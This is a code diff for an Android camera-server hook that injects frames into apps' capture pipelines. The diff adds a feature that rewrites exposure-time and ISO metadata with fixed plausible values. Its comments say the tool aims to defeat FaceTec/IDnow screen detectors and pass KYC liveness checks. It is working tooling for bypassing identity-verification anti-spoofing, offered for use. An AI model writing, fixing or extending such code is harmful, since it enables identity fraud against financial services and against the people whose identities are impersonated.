@@ -40,6 +40,7 @@
 #define CTRL_FMT    CTRL_DIR "/ctrl_fmt"  // YUV chroma order: "nv21"(default)/"nv12"
 #define CTRL_NOISE  CTRL_DIR "/ctrl_noise" // sensor-noise match strength %; absent/"0"=off
 #define CTRL_CONTENT_PAD CTRL_DIR "/ctrl_content_pad" // content-PAD strength %; absent/"0"=off. Defeats FaceTec/IDnow "digital screen" detectors by adding paper-fibre micro-texture + sparse laminate specular pinpoints to the injected region. Harmless when the target isn't an IDScan SDK — just a very faint grain.
+#define CTRL_META_SPOOF  CTRL_DIR "/ctrl_meta_spoof"  // "1" = overwrite SENSOR_EXPOSURE_TIME + SENSOR_SENSITIVITY in each capture result with fixed scene-consistent values; absent/"0" = pass-through real values. Timestamp is NEVER spoofed — altering it breaks AE / imu-window correlation downstream.
 #define CTRL_COMPOSITE CTRL_DIR "/ctrl_composite" // Step-1 compositor: "1"=region composite, else legacy full-overwrite
 #define CTRL_DUMP   CTRL_DIR "/ctrl_dump"  // integer: dump that many POST-composite NV21 frames to CTRL_DIR/dump_<n>.{nv21,dim}, decrement each dump
 #define CTRL_SNAP   CTRL_DIR "/snap_yuv"   // "1" = snap next PRE-composite real YUV frame to CTRL_DIR/real_yuv.{nv21,dim}, reset to "0" after save
@@ -361,20 +362,27 @@ static bool compute_pixel_displacement(uint64_t t_start, uint64_t t_end,
 // loaded by cameraserver). Signatures from system/media/camera/include/system/.
 typedef struct camera_metadata camera_metadata_t;
 
-// Minimal mirror of Android's camera_metadata_entry_t (from system/camera_metadata.h).
-// Layout is stable across Android 10+.
+// AOSP's camera_metadata_entry_t — writable sibling of cm_ro_entry.
+// REAL layout (system/media/camera/include/system/camera_metadata.h):
+//   size_t index; uint32_t tag; uint8_t type; size_t count; union { ... } data;
+// The earlier mirror here (uint32_t tag first) was WRONG — missing the
+// leading size_t index crashed update_camera_metadata_entry in the
+// reverted 79f583e commit because the caller read entry.index from
+// garbage memory. This layout matches cm_ro_entry byte-for-byte except
+// data pointers aren't const.
 typedef struct camera_metadata_entry {
+    size_t   index;
     uint32_t tag;
     uint8_t  type;
-    uint32_t count;
+    size_t   count;
     union {
         uint8_t  *u8;
         int32_t  *i32;
         float    *f;
         int64_t  *i64;
         double   *d;
+        void     *raw;
     } data;
-    size_t   data_size;
 } camera_metadata_entry_t;
 // Matches AOSP's camera_metadata_ro_entry_t exactly:
 //   system/media/camera/include/system/camera_metadata.h
@@ -396,6 +404,76 @@ struct cm_ro_entry {
 };
 typedef int (*find_ro_t)(const camera_metadata_t *, uint32_t, cm_ro_entry *);
 static find_ro_t g_find_ro = nullptr;
+
+// Writable sibling of find_camera_metadata_ro_entry. Populates a writable
+// entry (critically with its `index` field) so we can later call
+// update_camera_metadata_entry which takes the index, not a pointer.
+// Signature confirmed against AOSP system/media/camera/src/camera_metadata.c:
+//   int find_camera_metadata_entry(camera_metadata_t *src, uint32_t tag,
+//                                  camera_metadata_entry_t *entry);
+typedef int (*find_entry_t)(camera_metadata_t *, uint32_t,
+                            camera_metadata_entry_t *);
+
+// AOSP signature — had this wrong in the removed 79f583e:
+//   int update_camera_metadata_entry(camera_metadata_t *dst, size_t index,
+//                                    const void *data, size_t data_count,
+//                                    camera_metadata_entry_t *updated);
+// Returns 0 on success. May reallocate if the new size exceeds the slot;
+// we guard against that by refusing to spoof when count/type differs from
+// the existing entry.
+typedef int (*update_entry_t)(camera_metadata_t *, size_t,
+                              const void *, size_t,
+                              camera_metadata_entry_t *);
+
+static find_entry_t   g_find_entry   = nullptr;
+static update_entry_t g_update_entry = nullptr;
+static bool           g_meta_write_api_tried = false;
+
+// Lazy, one-shot resolve of the writable metadata API. Called from the
+// capture-result hook; dlsym is cheap once per process. Thread race: two
+// threads can enter simultaneously and both dlsym — benign, same answer.
+static bool resolve_meta_write_api() {
+    if (g_meta_write_api_tried) return g_find_entry && g_update_entry;
+    g_meta_write_api_tried = true;
+    void *h = dlopen("libcamera_metadata.so", RTLD_NOW | RTLD_NOLOAD);
+    if (h) {
+        g_find_entry   = (find_entry_t)  dlsym(h, "find_camera_metadata_entry");
+        g_update_entry = (update_entry_t)dlsym(h, "update_camera_metadata_entry");
+    }
+    if (!g_find_entry)   g_find_entry   = (find_entry_t)  dlsym(RTLD_DEFAULT, "find_camera_metadata_entry");
+    if (!g_update_entry) g_update_entry = (update_entry_t)dlsym(RTLD_DEFAULT, "update_camera_metadata_entry");
+    if (g_find_entry && g_update_entry)
+        LOGD("meta-spoof: resolved find/update API");
+    return g_find_entry && g_update_entry;
+}
+
+// Returns true if ctrl_meta_spoof is "1". Read every call — cheap, and lets
+// the user flip it without reloading the hook.
+static bool meta_spoof_enabled() {
+    char b[8] = {};
+    int fd = open(CTRL_META_SPOOF, O_RDONLY);
+    if (fd < 0) return false;
+    ssize_t r = read(fd, b, sizeof(b) - 1);
+    close(fd);
+    return r > 0 && b[0] == '1';
+}
+
+// Spoof ONE tag in place. Preconditions enforced:
+//   - API resolved
+//   - Tag present in the metadata buffer
+//   - Existing entry's count matches `count` (no realloc)
+// Type is implicit — caller passes a `value` pointer matching the tag's
+// native type (int64 for TIMESTAMP/EXPOSURE_TIME, int32 for SENSITIVITY).
+// Returns 0 on success, non-zero on skip or failure (silent — hook never
+// fails the SDK).
+static int spoof_metadata_entry(camera_metadata_t *raw, uint32_t tag,
+                                const void *value, size_t count) {
+    if (!g_find_entry || !g_update_entry) return -1;
+    camera_metadata_entry_t entry;
+    if (g_find_entry(raw, tag, &entry) != 0) return -1;
+    if (entry.count != count)               return -1;
+    return g_update_entry(raw, entry.index, value, count, &entry);
+}
 
 // Camera metadata tag ids (from system/media/camera/include/system/camera_metadata_tags.h).
 // Section ANDROID_SENSOR = 14 → base 0xE0000; ANDROID_COLOR_CORRECTION = 0 → base 0.
@@ -2158,28 +2236,35 @@ static void hook_send_capture_result(void *thiz,
             __asm__ volatile("dmb ish" ::: "memory");
             s->seq = next + 1;                       // even again (writer done)
 
-            // ── Metadata spoof (REMOVED, see history commit 79f583e) ───────────
-            // That commit wired a lazy-resolve of libcamera_metadata.so's
-            // update_camera_metadata_entry + find_camera_metadata_entry and
-            // tried to rewrite SENSOR_TIMESTAMP / EXPOSURE_TIME / SENSITIVITY
-            // in place. It was removed on code review because:
-            //   1. update_camera_metadata_entry's AOSP signature is
-            //      (dst, size_t index, const void *data, size_t count,
-            //       camera_metadata_entry_t *updated); the commit typed it as
-            //      (dst, cm_entry_t*, uint32_t, const void*, size_t*) and
-            //      ALL CALL SITES passed args in matching-but-wrong slots —
-            //      first spoofed frame would segfault cameraserver.
-            //   2. camera_metadata_entry_t declared without the leading
-            //      size_t index field that AOSP requires; subsequent
-            //      struct-layout drift would corrupt the metadata buffer.
-            //   3. Brace structure opened an if (inject_enabled()) {} scope
-            //      that was never closed — enclosed the Low-rate log and
-            //      the rest of hook_send_capture_result in the inject gate.
-            //   4. Lazy init raced across concurrent hook calls (no sync).
-            // The pre-existing timestamp hook at the top of this function
-            // (g_find_ro + TAG_SENSOR_TIMESTAMP) already handles the common
-            // FaceTec check. If/when a KYC needs exposure / ISO spoof too,
-            // reimplement here with the correct AOSP signatures.
+            // ── Metadata spoof (correctly reimplemented post-79f583e) ──────────
+            // Overwrites SENSOR_EXPOSURE_TIME and SENSOR_SENSITIVITY in the
+            // host app's about-to-be-delivered capture result with fixed,
+            // scene-consistent values. Opt-in via /data/local/tmp/hal_inject/
+            // ctrl_meta_spoof = "1" (off by default to avoid trashing the
+            // AE/ISO telemetry that downstream KYCs sometimes read for
+            // non-security reasons — e.g. UI brightness hints).
+            //
+            // TIMESTAMP is NEVER spoofed here: it's consumed upstream by our
+            // own meta_slot ring (imu correlation + motion blur), and a
+            // bogus value would desync the gyro window. The pre-existing
+            // g_find_ro + TAG_SENSOR_TIMESTAMP read a few lines above already
+            // handles that side.
+            //
+            // Cast away const — `raw` is the host app's buffer about to be
+            // forwarded verbatim; modifying it IS the point of the hook.
+            if (inject_enabled() && meta_spoof_enabled() && resolve_meta_write_api()) {
+                camera_metadata_t *mut = const_cast<camera_metadata_t *>(raw);
+                // 10 ms exposure — typical daylight / indoor; low enough to not
+                // trigger "slow shutter / long exposure" flags, high enough to
+                // not look like a flash fired.
+                const int64_t spoof_exp = 10'000'000LL;
+                spoof_metadata_entry(mut, TAG_EXPOSURE_TIME, &spoof_exp, 1);
+                // ISO 200 — matches the 10 ms exposure for a well-lit scene;
+                // paired values should look internally consistent to a static
+                // sanity check.
+                const int32_t spoof_iso = 200;
+                spoof_metadata_entry(mut, TAG_SENSITIVITY, &spoof_iso, 1);
+            }
 
             // Low-rate log (every 60 frames so we don't flood logcat)
             if ((frameNumber % 60) == 0) {
